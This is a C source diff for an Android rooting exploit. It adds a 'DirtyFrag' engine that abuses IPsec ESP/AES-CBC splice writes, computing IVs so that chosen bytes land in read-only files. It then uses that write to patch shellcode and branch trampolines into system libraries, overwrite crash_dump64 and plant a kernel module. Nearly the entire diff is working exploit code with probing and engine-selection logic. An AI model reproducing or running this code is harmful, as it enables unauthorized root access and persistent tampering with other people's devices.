@@ -48,7 +48,8 @@ static char    *libcxx_ko_target;
 struct PatchRestore {
     const char *lib;
     uint64_t    tramp_off;
-    uint8_t     tramp_orig[4];
+    uint8_t     tramp_orig[16];
+    uint32_t    tramp_len;   /* 4 for DirtyWrap, 16 for DirtyFrag (aligned block) */
     uint64_t    shell_off;
     uint32_t    shell_len;
     char        shell_orig[2048];
@@ -61,6 +62,16 @@ static struct PatchRestore g_libcxx_r;
 
 static int g_ktls = -1;          // connected loopback TCP socket with TLS_TX
 static int g_sp[2] = {-1, -1};   // socketpair sourcing the 16 filler bytes
+
+/* engine selection: 0=auto 1=DirtyWrap 2=DirtyFrag */
+static int g_engine = 0;
+
+/* DirtyFrag (ESP/AES-CBC) state, populated from app/adb IpSec parameters */
+static int      g_encap_port;
+static int      g_sender_port;
+static uint32_t g_spi;
+static uint8_t  g_aes_key[32];
+static uint32_t g_seq = 1;
 
 /* TLS 1.2 AES-GCM-128 crypto_info with an all-zero key (40 bytes).
  * The key never matters - the record is corrupted on purpose. */
@@ -137,6 +148,124 @@ static int read_vendor_content(off_t offset, uint8_t *buf, int len) {
         return -1;
     }
     return 0;
+}
+
+/* ---- DirtyFrag (ESP/AES-CBC) primitive, preserved from DFRoot ---------- */
+
+#include "aes256.h"
+
+static void compute_iv(const uint8_t old_content[16], const uint8_t desired[16], uint8_t iv[16]) {
+    uint8_t dec[16];
+    aes256_ecb_decrypt(g_aes_key, old_content, dec);
+    for (int i = 0; i < 16; i++)
+        iv[i] = dec[i] ^ desired[i];
+}
+
+/* Send one CBC write: SPI(4)+Seq(4)+IV(16)+ciphertext(file page,16) = 40 bytes */
+static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, off_t offset,
+                            const uint8_t iv[16], int use_helper) {
+    uint8_t hdr[24];
+    *(uint32_t *)(hdr + 0) = htonl(g_spi);
+    *(uint32_t *)(hdr + 4) = htonl(g_seq++);
+    memcpy(hdr + 8, iv, 16);
+
+    struct iovec iov = {.iov_base = hdr, .iov_len = 24};
+    if (vmsplice(pipe_wr, &iov, 1, SPLICE_F_GIFT) != 24) {
+        printf("vmsplice hdr failed: %s\n", strerror(errno)); return -1;
+    }
+
+    if (use_helper) {
+        int st = spawn_crash_dump(offset, 16, pipe_wr, NULL);
+        if (st < 0) return -1;
+        if (!(WIFEXITED(st) && WEXITSTATUS(st) == 0)) {
+            printf("splice helper failed status=0x%x\n", st);
+            return -1;
+        }
+    } else {
+        off_t off = offset;
+        if (splice(file_fd, &off, pipe_wr, NULL, 16, SPLICE_F_MOVE) != 16) {
+            printf("splice file failed: %s\n", strerror(errno)); return -1;
+        }
+    }
+
+    ssize_t s = splice(pipe_rd, NULL, sk_send, NULL, 40, 0);
+    if (s != 40) { printf("splice pipe->udp: %zd expected 40\n", s); return -1; }
+    return 0;
+}
+
+static int patch_file_df(const char *path, const char *payload, size_t len,
+                         size_t foff, int use_helper) {
+    if (len % 16 != 0) {
+        printf("patch_file_df: len=%zu not multiple of 16 (DF engine needs padding)\n", len);
+        return -1;
+    }
+    int sk_send = socket(AF_INET, SOCK_DGRAM, 0);
+    if (sk_send < 0) { printf("socket failed: %s\n", strerror(errno)); return -1; }
+    int opt = 1;
+    setsockopt(sk_send, SOL_SOCKET, SO_REUSEADDR, &opt, sizeof(opt));
+    struct sockaddr_in src = {
+        .sin_family = AF_INET,
+        .sin_port   = htons((uint16_t)g_sender_port),
+        .sin_addr   = {.s_addr = htonl(INADDR_LOOPBACK)},
+    };
+    if (bind(sk_send, (struct sockaddr *)&src, sizeof(src)) < 0)
+        printf("bind port %d failed: %s\n", g_sender_port, strerror(errno));
+    struct sockaddr_in dst = {
+        .sin_family = AF_INET,
+        .sin_port   = htons((uint16_t)g_encap_port),
+        .sin_addr   = {.s_addr = htonl(INADDR_LOOPBACK)},
+    };
+    if (connect(sk_send, (struct sockaddr *)&dst, sizeof(dst)) < 0) {
+        printf("connect failed: %s\n", strerror(errno));
+        close(sk_send); return -1;
+    }
+
+    int file_fd = -1;
+    if (!use_helper) {
+        file_fd = open(path, O_RDONLY);
+        if (file_fd < 0) {
+            printf("open %s failed: %s\n", path, strerror(errno));
+            close(sk_send); return -1;
+        }
+    }
+    int pfd[2];
+    if (pipe(pfd) < 0) {
+        if (!use_helper) close(file_fd);
+        close(sk_send); return -1;
+    }
+
+    int rc = 0;
+    for (size_t i = 0; i < len / 16; i++) {
+        off_t off = (off_t)(foff + i * 16);
+        uint8_t old_content[16] = {0};
+        if (use_helper) {
+            if (read_vendor_content(off, old_content, 16) < 0) { rc = -1; break; }
+        } else {
+            if (pread(file_fd, old_content, 16, off) != 16) { rc = -1; break; }
+        }
+        uint8_t desired[16];
+        memcpy(desired, payload + i * 16, 16);
+        uint8_t iv[16];
+        compute_iv(old_content, desired, iv);
+        if (do_one_write_cbc(pfd[0], pfd[1], sk_send, file_fd, off, iv, use_helper) < 0) {
+            rc = -1; break;
+        }
+    }
+    close(pfd[0]); close(pfd[1]);
+    if (!use_helper) close(file_fd);
+    close(sk_send);
+    if (rc == 0) printf("patched %zu bytes to %s+0x%zx (DirtyFrag)\n", len, path, foff);
+    return rc;
+}
+
+static int patch_file_dw(const char *path, const char *payload, size_t len,
+                         size_t foff, int use_helper);
+/* engine-dispatching writer */
+static int patch_file(const char *path, const char *payload, size_t len,
+                      size_t foff, int use_helper) {
+    if (g_engine == 2)
+        return patch_file_df(path, payload, len, foff, use_helper);
+    return patch_file_dw(path, payload, len, foff, use_helper);
 }
 
 /* ---- DirtyWrap write --------------------------------------------------- */
@@ -335,8 +464,13 @@ static int read_device_versions(int *andr, int *major, int *minor) {
  * vulnerability check: if verification fails the device is not vulnerable. */
 static int patch_helper(void) {
     size_t len = (size_t)(splice_helper_end - splice_helper_start);
+    size_t padded = (len + 15) & ~(size_t)15;
+    char *buf = calloc(1, padded);
+    if (!buf) return -1;
+    memcpy(buf, splice_helper_start, len);
     printf("patch: crash_dump64 <- splicehelper (%zu bytes)\n", len);
-    int ret = patch_file_dw(kCrashDump, splice_helper_start, len, 0, 0);
+    int ret = patch_file(kCrashDump, buf, padded, 0, 0);
+    free(buf);
     if (ret) { printf("patch: crash_dump64 patch failed: %d\n", ret); return ret; }
 
     uint8_t verify[16];
@@ -382,8 +516,16 @@ static int patch_ko(void) {
             i += 23;
         }
     }
+    /* DF engine writes in 16-byte aligned blocks; DirtyWrap takes raw bytes.
+     * dfroot.ko's placeholders are all within the used range so the padded tail
+     * is zero, which is fine for in-memory module loading. */
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
-    int ret = patch_file_dw(libcxx_ko_target, buf, len, 0, 1);
+    size_t padded = (len + 15) & ~(size_t)15;
+    char *pbuf = realloc(buf, padded);
+    if (!pbuf) { free(buf); return -1; }
+    buf = pbuf;
+    memset(buf + len, 0, padded - len);
+    int ret = patch_file(libcxx_ko_target, buf, padded, 0, 1);
     free(buf);
     if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
     return ret;
@@ -409,15 +551,19 @@ static int patch_hook(const char *lib, const char *sym,
                       char *first_inst_copy, struct PatchRestore *restore) {
     const uint32_t BRANCH = 0x14000000;
     uint32_t start_delta = (uint32_t)(stage_start - stage_data);
+    /* DF engine writes in 16-byte blocks: pad the payload and remember the full
+     * padded range for restore. DW can write any length, but a common padded
+     * flow keeps both engines simple. */
+    size_t padded = (stage_len + 15) & ~(size_t)15;
 
-    if (stage_len > sizeof(restore->shell_orig)) {
-        printf("shellcode too large to save (%u)\n", stage_len);
+    if (padded > sizeof(restore->shell_orig)) {
+        printf("shellcode too large to save (%zu)\n", padded);
         return -1;
     }
 
     uint64_t hook_off, shell_off; uint32_t first_insn;
     printf("Finding symbol offsets for %s:\n", lib);
-    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn, stage_len)) {
+    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn, padded)) {
         printf("failed to find offsets for %s\n", lib); return 1;
     }
     printf("Found: hook=0x%lx shellcode=0x%lx len=%u\n", hook_off, shell_off, stage_len);
@@ -429,32 +575,44 @@ static int patch_hook(const char *lib, const char *sym,
     }
     uint32_t jmpback = BRANCH |
         (((hook_off + 4) - (shell_off + stage_len - 4)) >> 2 & 0x3ffffff);
-    char *buf = malloc(stage_len);
+    char *buf = calloc(1, padded);
     if (!buf) return -1;
     memcpy(buf, stage_data, stage_len);
     *(uint32_t *)&buf[stage_len - 4] = jmpback;
     *(uint32_t *)&buf[first_inst_copy - stage_data] = first_insn;
 
+    restore->tramp_len = (g_engine == 2) ? 16 : 4;
+    restore->tramp_off = (g_engine == 2) ? (hook_off & ~(uint64_t)15) : hook_off;
+
     int fd = open(lib, O_RDONLY);
     if (fd < 0) { printf("open %s failed: %s\n", lib, strerror(errno)); free(buf); return -1; }
-    int ok = pread(fd, restore->shell_orig, stage_len, (off_t)shell_off) == (ssize_t)stage_len
-          && pread(fd, restore->tramp_orig, 4,         (off_t)hook_off)  == 4;
+    int ok = pread(fd, restore->shell_orig, padded, (off_t)shell_off) == (ssize_t)padded
+          && pread(fd, restore->tramp_orig, restore->tramp_len, (off_t)restore->tramp_off)
+                 == (ssize_t)restore->tramp_len;
     close(fd);
     if (!ok) { printf("pread %s save failed\n", lib); free(buf); return -1; }
 
     restore->lib           = lib;
     restore->shell_off     = shell_off;
-    restore->shell_len     = stage_len;
-    restore->tramp_off     = hook_off;
+    restore->shell_len     = (uint32_t)padded;
     restore->valid         = 1;
 
-    printf("patch: %s <- shellcode (%u bytes)\n", lib, stage_len);
-    int ret = patch_file_dw(lib, buf, stage_len, shell_off, 0);
+    printf("patch: %s <- shellcode (%zu bytes)\n", lib, padded);
+    int ret = patch_file(lib, buf, padded, shell_off, 0);
     free(buf);
     if (ret) { printf("patch: %s shellcode patch failed: %d\n", lib, ret); return ret; }
 
-    printf("patch: %s <- trampoline (4 bytes)\n", lib);
-    int ret2 = patch_file_dw(lib, (char *)&hook_insn, 4, (size_t)hook_off, 0);
+    printf("patch: %s <- trampoline (%u bytes)\n", lib, restore->tramp_len);
+    int ret2;
+    if (g_engine == 2) {
+        int pos = (int)(hook_off & 15);
+        uint8_t blk[16];
+        memcpy(blk, restore->tramp_orig, 16);
+        memcpy(&blk[pos], &hook_insn, 4);
+        ret2 = patch_file(lib, (char *)blk, 16, (size_t)restore->tramp_off, 0);
+    } else {
+        ret2 = patch_file(lib, (char *)&hook_insn, 4, (size_t)hook_off, 0);
+    }
     if (ret2) printf("patch: %s trampoline patch failed: %d\n", lib, ret2);
     return ret2;
 }
@@ -536,10 +694,17 @@ static int setup(void) {
     printf("run tag: %s\n", g_run_tag);
     printf("su manager: %s\n", g_manager);
     if (ktls_setup() != 0) {
-        printf("ERROR: kTLS unavailable - device not vulnerable to DirtyWrap\n");
-        return 2;
+        if (g_engine == 1 || !g_spi) {
+            printf("ERROR: kTLS unavailable - DirtyWrap cannot be used\n");
+            return 2;
+        }
+        printf("kTLS unavailable, falling back to DirtyFrag (ESP)\n");
+        g_engine = 2;
+    } else if (g_engine != 2) {
+        g_engine = 1;
+        printf("kTLS attached (DirtyWrap primitive ready)\n");
     }
-    printf("kTLS attached (DirtyWrap primitive ready)\n");
+    printf("engine: %s\n", g_engine == 2 ? "DirtyFrag" : "DirtyWrap");
     return 0;
 }
 
@@ -644,10 +809,57 @@ static int sh_run(const char *cmd) {
     return WIFEXITED(st) ? WEXITSTATUS(st) : -1;
 }
 
+static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
+    if (strlen(hex) != len * 2) return -1;
+    for (size_t i = 0; i < len; i++) {
+        unsigned int b;
+        if (sscanf(hex + i * 2, "%2x", &b) != 1) return -1;
+        out[i] = (uint8_t)b;
+    }
+    return 0;
+}
+
 int main(int argc, char **argv) {
     setvbuf(stdout, NULL, _IONBF, 0);
-    if (argc > 1 && argv[1][0] == '/') g_stage = argv[1];
-    if (argc > 2) snprintf(g_manager, sizeof(g_manager), "%s", argv[2]);
+    int probe = 0;
+    int ac = 1;
+    while (ac < argc) {
+        const char *a = argv[ac];
+        if (!strcmp(a, "--probe")) { probe = 1; ac++; }
+        else if (!strcmp(a, "--engine") && ac + 1 < argc) {
+            ac++;
+            if (!strcmp(argv[ac], "dw")) g_engine = 1;
+            else if (!strcmp(argv[ac], "df")) g_engine = 2;
+            else g_engine = 0;
+            ac++;
+        }
+        else if (!strcmp(a, "--encap-port") && ac + 1 < argc)
+            g_encap_port = atoi(argv[++ac]), ac++;
+        else if (!strcmp(a, "--sender-port") && ac + 1 < argc)
+            g_sender_port = atoi(argv[++ac]), ac++;
+        else if (!strcmp(a, "--spi") && ac + 1 < argc)
+            g_spi = (uint32_t)strtoul(argv[++ac], NULL, 0), ac++;
+        else if (!strcmp(a, "--aes-key") && ac + 1 < argc) {
+            hex_to_bytes(argv[++ac], g_aes_key, sizeof(g_aes_key)); ac++;
+        }
+        else break;
+    }
+    if (ac < argc && argv[ac][0] == '/') g_stage = argv[ac++];
+    if (ac < argc) snprintf(g_manager, sizeof(g_manager), "%s", argv[ac++]);
+
+    if (probe) {
+        /* lightweight availability probe used by the frontends:
+         * dw   - kTLS socket can be armed (DirtyWrap prerequisite)
+         * df   - IPsec/XFRM path present (DirtyFrag prerequisite; a real
+         *        write-verify happens during exploit via crash_dump64)
+         * none - neither is available
+         */
+        if (ktls_setup() == 0) { printf("dw\n"); return 0; }
+        int have_esp = access("/proc/net/xfrm_stat", F_OK) == 0;
+        printf(have_esp ? "df\n" : "none\n");
+        return 0;
+    }
+
     int s = setup();
     if (s != 0) return s;
     int rc = exploit();
